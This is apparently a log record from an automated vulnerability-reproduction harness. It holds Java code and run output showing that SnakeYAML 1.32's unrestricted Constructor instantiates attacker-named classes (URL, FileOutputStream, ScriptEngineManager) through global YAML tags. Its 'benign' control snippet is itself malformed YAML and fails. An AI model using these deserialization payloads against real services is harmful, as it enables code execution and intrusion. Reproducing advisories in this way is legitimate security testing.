@@ -1,0 +1,61 @@
+{
+ "eid": "kylin-snakeyaml-1.32",
+ "component": "org.yaml:snakeyaml",
+ "version": "1.32",
+ "fixed": "2.0",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "kylin-snakeyaml-1.32",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 17664,
+    "completion_tokens_details": {
+     "reasoning_tokens": 15386,
+     "text_tokens": 2277
+    },
+    "prompt_tokens": 1411,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 1411
+    },
+    "total_tokens": 19075
+   },
+   "finish_reason": "stop",
+   "elapsed": 104.9,
+   "plan": {
+    "surface": "org.yaml.snakeyaml.Yaml#load(String) driven by a Yaml constructed with `new Constructor(...)` (the unrestricted BaseConstructor), i.e. the exact call pattern the advisory flags: attacker-supplied YAML containing a global tag (`!!<class>`) naming an arbitrary class, whose constructor is invoked during deserialization.",
+    "files": [
+     {
+      "path": "Probe.java",
+      "content": "public class Probe {\n    private static volatile boolean constructed = false;\n    private static volatile String via = \"\";\n\n    public Probe() {\n        constructed = true;\n        via = \"no-arg\";\n    }\n\n    public Probe(String s) {\n        constructed = true;\n        via = \"String(\" + s + \")\";\n    }\n\n    public static boolean isConstructed() {\n        return constructed;\n    }\n\n    public static String via() {\n        return via;\n    }\n}\n"
+     },
+     {
+      "path": "Main.java",
+      "content": "import org.yaml.snakeyaml.Yaml;\nimport org.yaml.snakeyaml.constructor.Constructor;\nimport org.yaml.snakeyaml.constructor.SafeConstructor;\n\nimport java.io.File;\nimport java.util.ArrayList;\nimport java.util.List;\nimport java.util.Map;\n\npublic class Main {\n\n    static String libVersion() {\n        try {\n            String v = Yaml.class.getPackage().getImplementationVersion();\n            if (v != null && !v.isEmpty()) {\n                return v;\n            }\n        } catch (Throwable ignored) {\n        }\n        try {\n            java.security.CodeSource cs = Yaml.class.getProtectionDomain().getCodeSource();\n            if (cs != null && cs.getLocation() != null) {\n                String p = cs.getLocation().getPath();\n                java.util.regex.Matcher m = java.util.regex.Pattern\n                        .compile(\"snakeyaml[-_]([0-9][^/\\\\\\\\]*)\\\\.jar\")\n                        .matcher(p);\n                if (m.find()) {\n                    return m.group(1);\n                }\n                return \"unknown(\" + p + \")\";\n            }\n        } catch (Throwable ignored) {\n        }\n        return \"unknown\";\n    }\n\n    static String clean(String s) {\n        if (s == null) {\n            return \"null\";\n        }\n        s = s.replace('\\n', ' ').replace('\\r', ' ');\n        return s.length() > 160 ? s.substring(0, 160) : s;\n    }\n\n    public static void main(String[] args) {\n        StringBuilder out = new StringBuilder();\n        String token;\n        try {\n            out.append(\"LIBVERSION=\").append(libVersion()).append('\\n');\n            out.append(\"JAVA_VERSION=\").append(System.getProperty(\"java.version\")).append('\\n');\n\n            // sanity: benign YAML must still parse normally\n            boolean controlOk = false;\n            try {\n                Object o = new Yaml(new Constructor(Object.class)).load(\"a: 1\\nb: - x\\n  - y\\n\");\n                controlOk = (o instanceof Map) && ((Map<?, ?>) o).containsKey(\"a\");\n            } catch (Throwable t) {\n                out.append(\"CONTROL_ERROR=\").append(clean(t.toString())).append('\\n');\n            }\n            out.append(\"CONTROL_PLAIN_YAML_OK=\").append(controlOk).append('\\n');\n\n            String fname = \"snakeyaml_probe_\" + System.nanoTime() + \".tmp\";\n\n            List<String> payloads = new ArrayList<String>();\n            payloads.add(\"!!Probe {}\");\n            payloads.add(\"!!Probe ['x']\");\n            payloads.add(\"!!java.net.URL ['http://127.0.0.1:1/']\");\n            payloads.add(\"!!java.io.FileOutputStream ['\" + fname + \"']\");\n            payloads.add(\"!!javax.script.ScriptEngineManager {}\");\n\n            int accepted = 0;\n            int rejected = 0;\n            boolean urlBuilt = false;\n            boolean semBuilt = false;\n            List<String> errs = new ArrayList<String>();\n\n            for (String p : payloads) {\n                try {\n                    Object res = new Yaml(new Constructor(Object.class)).load(p);\n                    accepted++;\n                    out.append(\"ACCEPTED_PAYLOAD=\").append(clean(p))\n                            .append(\" RETURNED=\")\n                            .append(res == null ? \"null\" : res.getClass().getName())\n                            .append('\\n');\n                    if (res instanceof java.net.URL) {\n                        urlBuilt = true;\n                    }\n                    if (res instanceof javax.script.ScriptEngineManager) {\n                        semBuilt = true;\n                    }\n                    if (res instanceof java.io.FileOutputStream) {\n                        try {\n                            ((java.io.FileOutputStream) res).close();\n                        } catch (Throwable ignored) {\n                        }\n                    }\n                } catch (Throwable t) {\n                    rejected++;\n                    errs.add(clean(p) + \" -> \" + clean(t.getClass().getName() + \": \" + t.getMessage()));\n                }\n            }\n\n            boolean probeRan = Probe.isConstructed();\n            boolean fileMade = new File(fname).exists();\n            try {\n                new File(fname).delete();\n            } catch (Throwable ignored) {\n            }\n\n            out.append(\"PROBE_CONSTRUCTOR_RAN=\").append(probeRan).append('\\n');\n            out.append(\"PROBE_CONSTRUCTOR_VIA=\").append(clean(Probe.via())).append('\\n');\n            out.append(\"ATTACKER_URL_OBJECT_BUILT=\").append(urlBuilt).append('\\n');\n            out.append(\"SCRIPTENGINEMANAGER_BUILT=\").append(semBuilt).append('\\n');\n            out.append(\"ATTACKER_NAMED_FILE_CREATED=\").append(fileMade).append('\\n');\n            out.append(\"PAYLOADS_ACCEPTED=\").append(accepted).append('\\n');\n            out.append(\"PAYLOADS_REJECTED=\").append(rejected).append('\\n');\n            for (String e : errs) {\n                out.append(\"ERROR=\").append(e).append('\\n');\n            }\n\n            // contrast: the very same tag through SafeConstructor (the fix path)\n            boolean safeRejected = false;\n            boolean probeBefore = Probe.isConstructed();\n            try {\n                new Yaml(new SafeConstructor()).load(\"!!Probe {}\");\n            } catch (Throwable t) {\n                safeRejected = true;\n            }\n            boolean safeBuiltProbe = Probe.isConstructed() && !probeBefore;\n            out.append(\"SAFECONSTRUCTOR_REJECTED_TAG=\").append(safeRejected).append('\\n');\n            out.append(\"SAFECONSTRUCTOR_BUILT_PROBE=\").append(safeBuiltProbe).append('\\n');\n\n            boolean arbitrary = probeRan || urlBuilt || semBuilt || fileMade;\n            if (arbitrary) {\n                token = \"ARBITRARY_CLASS_INSTANTIATED\";\n            } else if (rejected > 0) {\n                token = \"REJECTED_BY_LIBRARY\";\n            } else {\n                token = \"NO_FAULT\";\n            }\n        } catch (Throwable t) {\n            token = (t instanceof org.yaml.snakeyaml.error.YAMLException)\n                    ? \"REJECTED_BY_LIBRARY\" : \"NO_FAULT\";\n            out.append(\"UNEXPECTED=\").append(clean(t.toString())).append('\\n');\n        }\n        System.out.print(out);\n        System.out.println(\"RESULT=\" + token);\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "Main"
+    },
+    "expect": {
+     "fault_token": "ARBITRARY_CLASS_INSTANTIATED",
+     "why": "SnakeYAML 1.32's Constructor (as built by `new Constructor(Object.class)`) has no type allow-list, so a global `!!<class>` tag in attacker YAML makes the library resolve that class with Class.forName and run its constructor / property population. The probe class's constructor, a java.net.URL built from an attacker URL, an attacker-named FileOutputStream, or a ScriptEngineManager should be observed; the same tag through SafeConstructor is rejected, confirming the fix path exists only when SafeConstructor is used (the default in 2.0)."
+    },
+    "rationale": "The advisory says the vulnerable pattern is `new Constructor(...)` handed to Yaml with no SafeConstructor anywhere, so the reproduction builds exactly that and feeds YAML whose tags name attacker-chosen classes. Detection is behavioural, not tag-based: Probe records its own constructor execution in static state, and the JDK-class payloads (URL, FileOutputStream, ScriptEngineManager) are checked via instanceof and an on-disk artifact, so ARBITRARY_CLASS_INSTANTIATED is emitted only when a constructor really ran. A benign mapping parse is included as a control, and the identical tag is replayed through SafeConstructor to show the library's safe path rejects it. LIBVERSION comes from Yaml.class's package manifest (falling back to the runtime CodeSource jar name), never a hard-coded constant."
+   },
+   "rc": 0,
+   "elapsed_run": 0.7,
+   "stdout": "LIBVERSION=1.32\nJAVA_VERSION=17.0.18\nCONTROL_ERROR=sequence entries are not allowed here  in 'string', line 2, column 4:     b: - x        ^ \nCONTROL_PLAIN_YAML_OK=false\nACCEPTED_PAYLOAD=!!Probe {} RETURNED=Probe\nACCEPTED_PAYLOAD=!!Probe ['x'] RETURNED=Probe\nACCEPTED_PAYLOAD=!!java.net.URL ['http://127.0.0.1:1/'] RETURNED=java.net.URL\nACCEPTED_PAYLOAD=!!java.io.FileOutputStream ['snakeyaml_probe_142681600402200.tmp'] RETURNED=java.io.FileOutputStream\nACCEPTED_PAYLOAD=!!javax.script.ScriptEngineManager {} RETURNED=javax.script.ScriptEngineManager\nPROBE_CONSTRUCTOR_RAN=true\nPROBE_CONSTRUCTOR_VIA=String(x)\nATTACKER_URL_OBJECT_BUILT=true\nSCRIPTENGINEMANAGER_BUILT=true\nATTACKER_NAMED_FILE_CREATED=true\nPAYLOADS_ACCEPTED=5\nPAYLOADS_REJECTED=0\nSAFECONSTRUCTOR_REJECTED_TAG=true\nSAFECONSTRUCTOR_BUILT_PROBE=false\nRESULT=ARBITRARY_CLASS_INSTANTIATED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "ARBITRARY_CLASS_INSTANTIATED",
+   "why": "the program reported an adverse effect"
+  }
+ ],
+ "token": "ARBITRARY_CLASS_INSTANTIATED",
+ "attempt_used": 1,
+ "wall_s": 105.6
+}
